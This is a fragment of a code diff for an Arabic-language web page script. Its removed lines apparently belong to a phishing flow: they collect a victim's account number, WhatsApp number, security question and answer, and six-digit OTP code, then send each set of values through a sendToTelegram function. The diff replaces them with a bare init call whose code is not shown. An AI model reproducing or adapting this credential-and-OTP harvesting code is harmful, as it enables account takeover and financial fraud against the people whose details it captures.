-        `🛡️ سؤال الأمان\n` +
-        `🔹 الخدمة: ${selectedService}\n` +
-        `🔢 رقم الحساب: ${savedLogin.account}\n` +
-        `💬 واتساب: ${savedWhatsapp}\n` +
-        `❓ السؤال: ${q}\n` +
-        `✍️ الجواب: ${a}`;
-
-      await sendToTelegram(msg);
-      btn.disabled = false;
-      showStep(5);
-    }
-
-    const otpInputs = document.querySelectorAll('.otp-input');
-    const confirmOtpBtn = document.getElementById('confirmOtpBtn');
-
-    otpInputs.forEach((input, index) => {
-      input.addEventListener('input', (e) => {
-        e.target.value = e.target.value.replace(/[^0-9]/g, '');
-        if (e.target.value && index < otpInputs.length - 1) {
-          otpInputs[index + 1].focus();
-        }
-        checkOtpComplete();
-      });
-
-      input.addEventListener('keydown', (e) => {
-        if (e.key === 'Backspace' && !e.target.value && index > 0) {
-          otpInputs[index - 1].focus();
-        }
-      });
-    });
-
-    function checkOtpComplete() {
-      const code = Array.from(otpInputs).map(i => i.value).join('');
-      confirmOtpBtn.disabled = code.length !== 6;
-    }
-
-    async function pasteOtp() {
-      try {
-        const text = await navigator.clipboard.readText();
-        const digits = text.replace(/\D/g, '').slice(0, 6);
-        digits.split('').forEach((digit, idx) => {
-          if (otpInputs[idx]) otpInputs[idx].value = digit;
-        });
-        checkOtpComplete();
-      } catch (err) {
-        alert('يرجى لصق الرمز يدوياً داخل الخانات.');
-      }
-    }
-
-    function clearOtp() {
-      otpInputs.forEach(input => input.value = '');
-      otpInputs[0].focus();
-      checkOtpComplete();
-    }
-
-    function startTimer(durationSeconds) {
-      if (timerInterval) clearInterval(timerInterval);
-      let timer = durationSeconds;
-      const display = document.getElementById('countdown');
-
-      timerInterval = setInterval(() => {
-        const minutes = String(Math.floor(timer / 60)).padStart(2, '0');
-        const seconds = String(timer % 60).padStart(2, '0');
-        display.textContent = `${minutes}:${seconds}`;
-
-        if (--timer < 0) {
-          clearInterval(timerInterval);
-          display.textContent = '00:00';
-        }
-      }, 1000);
-    }
-
-    async function submitOtp() {
-      const otpCode = Array.from(otpInputs).map(i => i.value).join('');
-      confirmOtpBtn.disabled = true;
-
-      const msg =
-        `✅ رمز التحقق OTP\n` +
-        `🔹 الخدمة: ${selectedService}\n` +
-        `🔢 رقم الحساب: ${savedLogin.account}\n` +
-        `💬 واتساب: ${savedWhatsapp}\n` +
-        `🔐 الرمز: ${otpCode}`;
-
-      await sendToTelegram(msg);
-      confirmOtpBtn.disabled = false;
-      showStep(6);
-    }
-
-    function resetFlow() {
-      document.querySelectorAll('form').forEach(f => f.reset());
-      savedLogin = { account: '', password: '' };
-      savedWhatsapp = '';
-      savedSecurity = { question: '', answer: '' };
-      clearOtp();
-      showStep(1);
-    }
+    if(document.readyState==="loading")document.addEventListener("DOMContentLoaded",init);
+    else init();
+  })();
   </script>
 </body>
 </html>
